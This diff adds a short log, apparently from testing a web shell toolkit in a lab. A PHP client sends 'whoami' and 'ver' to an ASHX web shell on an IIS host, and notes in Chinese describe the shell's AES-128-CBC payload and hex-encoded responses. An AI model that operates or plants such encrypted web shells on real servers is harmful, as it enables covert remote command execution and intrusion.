@@ -1,0 +1,12 @@
+$ php workspx-connect\d_send.php http://192.168.142.137:8086/d3b_ashx_encresp.ashx whoami
+CMD: whoami
+---
+iis apppool\defaultapppool
+
+$ php workspx-connect\d_send.php http://192.168.142.137:8086/d3b_ashx_encresp.ashx ver
+CMD: ver
+---
+Microsoft Windows [版本 10.0.18363.418]
+
+载荷: raw AES-128-CBC(IV=key) octet-stream / 响应 hex 链四步恢复
+宿主: vm1 IIS :8086 (d3b_ashx_encresp.ashx)
